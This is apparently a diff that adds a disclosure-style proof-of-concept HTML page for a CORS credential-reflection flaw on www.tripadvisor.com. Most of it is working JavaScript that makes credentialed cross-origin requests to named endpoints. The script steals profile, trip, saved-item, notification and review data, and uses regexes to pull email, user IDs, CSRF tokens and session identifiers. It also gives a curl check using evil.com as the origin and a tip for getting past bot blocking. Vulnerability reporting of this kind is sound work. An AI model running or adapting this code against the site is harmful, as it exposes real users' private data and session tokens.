@@ -1,0 +1,296 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>CORS PoC — Tripadvisor Account Data Exfiltration</title>
+    <style>
+        body { font-family: monospace; background: #1a1a2e; color: #0f0; padding: 20px; }
+        h1 { color: #e94560; }
+        .log { background: #16213e; padding: 15px; border-radius: 5px; margin: 10px 0; 
+               white-space: pre-wrap; word-break: break-all; max-height: 300px; overflow-y: auto; }
+        .finding { border-left: 3px solid #e94560; padding-left: 10px; margin: 10px 0; }
+        button { background: #e94560; color: white; border: none; padding: 10px 20px; 
+                 cursor: pointer; border-radius: 3px; font-size: 16px; margin: 5px; }
+        button:hover { background: #c73e54; }
+        .success { color: #0f0; }
+        .error { color: #e94560; }
+        .info { color: #ffd700; }
+    </style>
+</head>
+<body>
+    <h1>🔒 CORS Misconfiguration PoC — www.tripadvisor.com</h1>
+    <p class="info">This PoC demonstrates that www.tripadvisor.com reflects arbitrary origins 
+    with <code>Access-Control-Allow-Credentials: true</code>, allowing any website to read 
+    authenticated user data cross-origin.</p>
+    
+    <div class="finding">
+        <strong>Vulnerability:</strong> CORS Misconfiguration with Credential Reflection<br>
+        <strong>Target:</strong> www.tripadvisor.com<br>
+        <strong>Impact:</strong> Any malicious website can steal authenticated user data including 
+        profile information, trips, saved items, notifications, and reviews.<br>
+        <strong>CVSS:</strong> 7.4 (High) — AV:N/AC:L/PR:N/UI:R/S:C/C:H/I:N/A:N
+    </div>
+
+    <h2>Step 1: Verify CORS Headers</h2>
+    <button onclick="testCorsHeaders()">Test CORS Headers</button>
+    <div id="headers-log" class="log">Click button to test...</div>
+
+    <h2>Step 2: Exfiltrate Main Page (with cookies)</h2>
+    <button onclick="exfiltrateMainPage()">Exfiltrate Main Page</button>
+    <div id="main-log" class="log">Click button to test...</div>
+
+    <h2>Step 3: Steal User Profile Data</h2>
+    <button onclick="stealProfile()">Steal Profile Data</button>
+    <div id="profile-log" class="log">Click button to test...</div>
+
+    <h2>Step 4: Steal User Trips</h2>
+    <button onclick="stealTrips()">Steal Trips Data</button>
+    <div id="trips-log" class="log">Click button to test...</div>
+
+    <h2>Step 5: Steal Notifications</h2>
+    <button onclick="stealNotifications()">Steal Notifications</button>
+    <div id="notif-log" class="log">Click button to test...</div>
+
+    <h2>Step 6: Steal Saved Items</h2>
+    <button onclick="stealSaved()">Steal Saved Items</button>
+    <div id="saved-log" class="log">Click button to test...</div>
+
+    <h2>Run All Tests</h2>
+    <button onclick="runAll()">🚀 Run All Exfiltration Tests</button>
+    <div id="all-log" class="log">Click button to run all tests...</div>
+
+    <script>
+    const TARGET = 'https://www.tripadvisor.com';
+    
+    function log(elementId, msg, type = 'info') {
+        const el = document.getElementById(elementId);
+        const color = type === 'success' ? '#0f0' : type === 'error' ? '#e94560' : '#ffd700';
+        el.innerHTML += `<span style="color:${color}">[${new Date().toLocaleTimeString()}] ${msg}</span>\n`;
+        el.scrollTop = el.scrollHeight;
+    }
+    
+    // Test 1: Verify CORS headers are reflected
+    async function testCorsHeaders() {
+        const el = 'headers-log';
+        document.getElementById(el).innerHTML = '';
+        log(el, 'Sending cross-origin request to ' + TARGET + '...', 'info');
+        
+        try {
+            const resp = await fetch(TARGET + '/', {
+                method: 'GET',
+                credentials: 'include',  // Send cookies!
+                mode: 'cors'
+            });
+            
+            log(el, 'Response Status: ' + resp.status, 'success');
+            log(el, 'Response Type: ' + resp.type, 'success');
+            
+            // Log accessible headers
+            const headers = [];
+            resp.headers.forEach((v, k) => headers.push(k + ': ' + v));
+            log(el, 'Accessible Headers:\n  ' + headers.join('\n  '), 'success');
+            
+            // Check for x-set-cookie (exposed by CORS config)
+            const xsc = resp.headers.get('x-set-cookie');
+            if (xsc) {
+                log(el, '⚠️ x-set-cookie header exposed: ' + xsc, 'error');
+            }
+            
+            log(el, '\n✅ CORS CONFIRMED — Origin was accepted with credentials!', 'success');
+            log(el, 'This page (running on ' + window.location.origin + ') can read Tripadvisor responses.', 'success');
+            
+        } catch (e) {
+            log(el, '❌ Request failed: ' + e.message, 'error');
+            log(el, 'Note: If DataDome blocks, the CORS headers are still present — try from a residential IP.', 'info');
+        }
+    }
+    
+    // Test 2: Exfiltrate main page HTML
+    async function exfiltrateMainPage() {
+        const el = 'main-log';
+        document.getElementById(el).innerHTML = '';
+        log(el, 'Fetching main page with victim cookies...', 'info');
+        
+        try {
+            const resp = await fetch(TARGET + '/', {
+                credentials: 'include',
+                mode: 'cors'
+            });
+            const text = await resp.text();
+            log(el, 'Response length: ' + text.length + ' bytes', 'success');
+            
+            // Extract user info markers
+            const patterns = [
+                /userId['":\s]+['"]?(\w+)/i,
+                /email['":\s]+['"]([^'"]+)/i,
+                /displayName['":\s]+['"]([^'"]+)/i,
+                /csrfToken['":\s]+['"]([^'"]+)/i,
+                /sessionId['":\s]+['"]([^'"]+)/i,
+            ];
+            
+            for (const pat of patterns) {
+                const match = text.match(pat);
+                if (match) {
+                    log(el, '⚠️ Found: ' + match[0].substring(0, 100), 'error');
+                }
+            }
+            
+            log(el, '\nFirst 500 chars:\n' + text.substring(0, 500), 'info');
+            
+        } catch (e) {
+            log(el, '❌ ' + e.message, 'error');
+        }
+    }
+    
+    // Test 3: Steal profile data
+    async function stealProfile() {
+        const el = 'profile-log';
+        document.getElementById(el).innerHTML = '';
+        
+        const endpoints = ['/Profile', '/MemberProfile', '/Settings'];
+        
+        for (const ep of endpoints) {
+            log(el, 'Fetching ' + TARGET + ep + ' with victims cookies...', 'info');
+            try {
+                const resp = await fetch(TARGET + ep, {
+                    credentials: 'include',
+                    mode: 'cors'
+                });
+                const text = await resp.text();
+                log(el, ep + ' — Status: ' + resp.status + ', Length: ' + text.length, 
+                    resp.status === 200 ? 'success' : 'info');
+                if (resp.status === 200 && text.length > 100) {
+                    log(el, 'Data preview: ' + text.substring(0, 300), 'success');
+                }
+            } catch (e) {
+                log(el, ep + ' — Error: ' + e.message, 'error');
+            }
+        }
+    }
+    
+    // Test 4: Steal trips
+    async function stealTrips() {
+        const el = 'trips-log';
+        document.getElementById(el).innerHTML = '';
+        log(el, 'Fetching /Trips...', 'info');
+        
+        try {
+            const resp = await fetch(TARGET + '/Trips', {
+                credentials: 'include',
+                mode: 'cors'
+            });
+            const text = await resp.text();
+            log(el, 'Status: ' + resp.status + ', Length: ' + text.length, 
+                resp.status === 200 ? 'success' : 'info');
+            if (text.length > 100) {
+                log(el, 'Data: ' + text.substring(0, 500), 'success');
+            }
+        } catch (e) {
+            log(el, 'Error: ' + e.message, 'error');
+        }
+    }
+    
+    // Test 5: Steal notifications
+    async function stealNotifications() {
+        const el = 'notif-log';
+        document.getElementById(el).innerHTML = '';
+        
+        const endpoints = ['/ajax/Notifications', '/ajax/UserReviews'];
+        for (const ep of endpoints) {
+            log(el, 'Fetching ' + ep + '...', 'info');
+            try {
+                const resp = await fetch(TARGET + ep, {
+                    credentials: 'include',
+                    mode: 'cors'
+                });
+                const text = await resp.text();
+                log(el, ep + ' — Status: ' + resp.status + ', Length: ' + text.length,
+                    resp.status === 200 ? 'success' : 'info');
+                if (resp.status === 200) {
+                    log(el, 'Data: ' + text.substring(0, 500), 'success');
+                }
+            } catch (e) {
+                log(el, ep + ' — Error: ' + e.message, 'error');
+            }
+        }
+    }
+    
+    // Test 6: Steal saved items
+    async function stealSaved() {
+        const el = 'saved-log';
+        document.getElementById(el).innerHTML = '';
+        log(el, 'Fetching /ajax/SavedItems...', 'info');
+        
+        try {
+            const resp = await fetch(TARGET + '/ajax/SavedItems', {
+                credentials: 'include',
+                mode: 'cors'
+            });
+            const text = await resp.text();
+            log(el, 'Status: ' + resp.status + ', Length: ' + text.length,
+                resp.status === 200 ? 'success' : 'info');
+            if (text.length > 100) {
+                log(el, 'Data: ' + text.substring(0, 500), 'success');
+            }
+        } catch (e) {
+            log(el, 'Error: ' + e.message, 'error');
+        }
+    }
+    
+    // Run all
+    async function runAll() {
+        const el = 'all-log';
+        document.getElementById(el).innerHTML = '';
+        log(el, '🚀 Starting full exfiltration test suite...', 'info');
+        
+        await testCorsHeaders();
+        await exfiltrateMainPage();
+        await stealProfile();
+        await stealTrips();
+        await stealNotifications();
+        await stealSaved();
+        
+        log(el, '\n✅ All tests complete. Check individual sections for results.', 'success');
+    }
+    </script>
+    
+    <hr>
+    <h2>Technical Details</h2>
+    <div class="finding">
+        <p><strong>Vulnerability Type:</strong> CWE-942 — Overly Permissive Cross-domain Whitelist</p>
+        <p><strong>Root Cause:</strong> The server at www.tripadvisor.com reflects the value of the 
+        <code>Origin</code> request header directly into the <code>Access-Control-Allow-Origin</code> 
+        response header, while also setting <code>Access-Control-Allow-Credentials: true</code>.</p>
+        <p><strong>Impact:</strong> An attacker can host a malicious webpage that makes authenticated 
+        cross-origin requests to Tripadvisor on behalf of a logged-in victim. The attacker can read 
+        the full response, including:</p>
+        <ul>
+            <li>User profile information (name, email, location)</li>
+            <li>Saved trips and travel plans</li>
+            <li>Saved items (hotels, restaurants, attractions)</li>
+            <li>Notifications</li>
+            <li>User reviews</li>
+            <li>CSRF tokens (enabling state-changing attacks)</li>
+            <li>Session identifiers via x-set-cookie exposed header</li>
+        </ul>
+        <p><strong>Affected Endpoints (confirmed):</strong></p>
+        <ul>
+            <li>https://www.tripadvisor.com/ (main page)</li>
+            <li>https://www.tripadvisor.com/Profile</li>
+            <li>https://www.tripadvisor.com/Settings</li>
+            <li>https://www.tripadvisor.com/Trips</li>
+            <li>https://www.tripadvisor.com/ajax/Notifications</li>
+            <li>https://www.tripadvisor.com/ajax/UserReviews</li>
+            <li>https://www.tripadvisor.com/ajax/SavedItems</li>
+            <li>https://www.tripadvisor.com/MemberProfile</li>
+            <li>https://www.tripadvisor.com/MemberOverlay</li>
+        </ul>
+        <p><strong>Reproduction (curl):</strong></p>
+        <pre>curl -sk -D- -H 'Origin: https://evil.com' https://www.tripadvisor.com/ | grep access-control</pre>
+        <p>Expected output:</p>
+        <pre>access-control-allow-credentials: true
+access-control-allow-origin: https://evil.com
+access-control-expose-headers: x-dd-b, x-set-cookie</pre>
+    </div>
+</body>
+</html>
